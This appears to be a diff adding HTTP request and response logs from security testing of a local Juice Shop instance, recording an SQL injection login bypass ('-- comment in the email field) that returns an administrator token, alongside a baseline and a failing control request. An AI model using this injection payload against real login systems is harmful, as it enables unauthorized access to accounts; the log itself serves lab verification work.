@@ -55,3 +55,60 @@ Connection: keep-alive
 Keep-Alive: timeout=5
 
 Invalid email or password.
+
+--- F2 BASELINE (2026-11-28T16:57:03Z) target=http://127.0.0.1:3000 ---
+REQUEST: POST http://127.0.0.1:3000/rest/user/login -H Content-Type:application/json -d {"email":"admin@juice-sh.op","password":"admin123"}
+RESPONSE:
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 784
+ETag: W/"310-YFU2wzwi95xKz+5tETtV96tYMFM"
+Vary: Accept-Encoding
+Date: Sat, 28 Nov 2026 16:57:03 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yOCAxNjoxODo1OS44NDAgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yOCAxNjoxODo1OS44NDAgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU4ODUwMjR9.t_6ZYJkjef8jzMHwMED4Iz9MQwg8TstncqmFpewpzG0pk-mi6SLh6V9DbNsmffGTF8cyYvwZK3i3c9o3CwrxtE7RUif4B_Zt0ar1Dfekafb-SGn4AFXfQ1-loKIKodOqYGoxDYo4vU7T2plJCtJj3S0tgLSPiAPBPEoEEXXLGPU","bid":1,"umail":"admin@juice-sh.op"}}
+
+--- F2 EXPLOIT (2026-11-28T16:57:03Z) target=http://127.0.0.1:3000 ---
+REQUEST: POST http://127.0.0.1:3000/rest/user/login -H Content-Type:application/json -d {"email":"admin@juice-sh.op' -- ","password":"x"}
+RESPONSE:
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 784
+ETag: W/"310-YFU2wzwi95xKz+5tETtV96tYMFM"
+Vary: Accept-Encoding
+Date: Sat, 28 Nov 2026 16:57:03 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yOCAxNjoxODo1OS44NDAgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yOCAxNjoxODo1OS44NDAgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU4ODUwMjR9.t_6ZYJkjef8jzMHwMED4Iz9MQwg8TstncqmFpewpzG0pk-mi6SLh6V9DbNsmffGTF8cyYvwZK3i3c9o3CwrxtE7RUif4B_Zt0ar1Dfekafb-SGn4AFXfQ1-loKIKodOqYGoxDYo4vU7T2plJCtJj3S0tgLSPiAPBPEoEEXXLGPU","bid":1,"umail":"admin@juice-sh.op"}}
+
+--- F2 CONTROL (2026-11-28T16:57:03Z) target=http://127.0.0.1:3000 ---
+REQUEST: POST http://127.0.0.1:3000/rest/user/login -H Content-Type:application/json -d {"email":"nobody@nowhere.tld' -- ","password":"x"}
+RESPONSE:
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sat, 28 Nov 2026 16:57:03 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+Invalid email or password.
